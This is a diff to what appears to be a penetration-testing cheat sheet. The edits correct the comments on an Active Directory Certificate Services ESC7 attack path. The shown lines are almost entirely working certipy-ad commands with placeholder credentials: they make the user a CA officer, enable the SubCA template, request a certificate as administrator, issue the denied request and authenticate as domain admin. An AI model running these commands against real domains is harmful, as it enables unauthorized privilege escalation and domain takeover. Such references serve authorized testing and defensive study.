@@ -2475,17 +2475,17 @@ certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'U
 # 4. Authenticate with the certificate
 certipy-ad auth -pfx administrator.pfx -dc-ip <DC_IP> -domain <DOMAIN>
 
-# Attack path 2: ManageCA + ManageCertificates → SubCA (works with no CA restart; this is the ESC7 path that always works)
+# Attack path 2: ManageCA + ManageCertificates → SubCA (needs no CA restart)
 # 1. Add yourself as CA officer so you also hold ManageCertificates
 certipy-ad ca -ca '<CA_NAME>' -add-officer '<USER>' -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
 # 2. Enable the built-in SubCA template on the CA (ManageCA)
 certipy-ad ca -ca '<CA_NAME>' -enable-template SubCA -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
-# 3. Request a certificate as domain admin — denied because SubCA needs CA Admin approval; note the request ID
+# 3. Request a certificate as domain admin — denied because a normal user cannot enrol in SubCA. Note the request ID and answer y to save the private key
 certipy-ad req -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template 'SubCA' -upn 'administrator@<DOMAIN>' -target <DC_IP>
 
-# 4. Approve the pending request (ManageCertificates)
+# 4. Issue the denied request (ManageCertificates)
 certipy-ad ca -ca '<CA_NAME>' -issue-request <REQUEST_ID> -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP>
 
 # 5. Retrieve the now-issued certificate
